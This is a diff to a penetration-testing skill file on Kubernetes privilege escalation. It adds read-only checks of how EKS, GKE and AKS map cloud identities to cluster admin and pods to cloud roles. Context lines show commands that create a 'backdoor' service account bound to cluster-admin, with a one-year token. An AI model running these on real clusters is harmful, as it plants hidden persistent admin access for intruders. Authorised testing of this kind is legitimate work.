@@ -4,7 +4,7 @@ description: Finds a path from a service account to cluster admin through exec, 
 category: Cloud and containers
 keywords: [kubectl auth can-i, ClusterRole, pods/exec, pods/portforward, "system:masters", ServiceAccount]
 roe_tier: operator-go
-version: "1.0.0"
+version: "1.1.0"
 ---
 
 > Ported from Decepticon v2.2.2 (BitterSecurity, Apache-2.0) and modified for Oddjob. See LICENSE-THIRD-PARTY. Commands here are run by the operator from an authorised testing host: Ghosts run only their own task kinds. Record results in Oddjob (add_finding, add_logbook_entry). Stay inside scope and the rules of engagement.
@@ -160,6 +160,27 @@ kubectl create sa backdoor -n kube-system
 kubectl create clusterrolebinding backdoor --clusterrole=cluster-admin --serviceaccount=kube-system:backdoor
 TOKEN=$(kubectl create token backdoor -n kube-system --duration=8760h)   # 1 year
 ```
+
+## Managed clusters: who does the cloud let in?
+
+On EKS, GKE and AKS a second list decides who is an administrator, and it is not in the RBAC objects. Check it with **given** read access. All of these only read.
+
+| Service | Where identities are mapped | Look for |
+|---|---|---|
+| EKS | `kubectl -n kube-system get configmap aws-auth -o yaml`, and `aws eks list-access-entries --cluster-name NAME` | A role many people or a pipeline can assume in `system:masters`, or with `AmazonEKSClusterAdminPolicy` |
+| GKE | `gcloud projects get-iam-policy PROJECT`, and cluster role bindings | `roles/container.admin` given widely. A binding to `system:authenticated` lets in **anyone with a Google account** |
+| AKS | `az aks show -g GROUP -n NAME --query "{local:disableLocalAccounts,aad:aadProfile}"` | Local accounts still on: anyone who may list admin credentials skips Entra sign-in |
+
+Then the other direction, from a pod to the cloud:
+
+1. **Which identity does a pod get?** EKS: the `eks.amazonaws.com/role-arn` annotation on service accounts, or `aws eks list-pod-identity-associations`. GKE: `iam.gke.io/gcp-service-account`. AKS: `azure.workload.identity/client-id`.
+2. **Is the trust narrow?** For EKS, read the role's trust policy. The `sub` condition must name one namespace and one service account. `StringLike` with `system:serviceaccount:*` lets any pod use the role.
+3. **Can a pod reach the node's own identity?** If so, every pod shares it. Settings to read: the metadata hop limit on EKS (1 blocks ordinary pods), and whether Workload Identity is on for each GKE node pool. See `dcp-cloud-imds-pivot`.
+4. **Who can create a pod in a namespace with a strong identity?** That right equals the identity.
+
+A mapping is proven by the setting and the identity you were given. Do not take a token from a pod or node to show it without a person's approval. A provider's own components with wide rights are normal; leave them out.
+
+This section is drawn from secskills (trilwu/secskills, commit ca53957, MIT) and rewritten.
 
 ## References
 
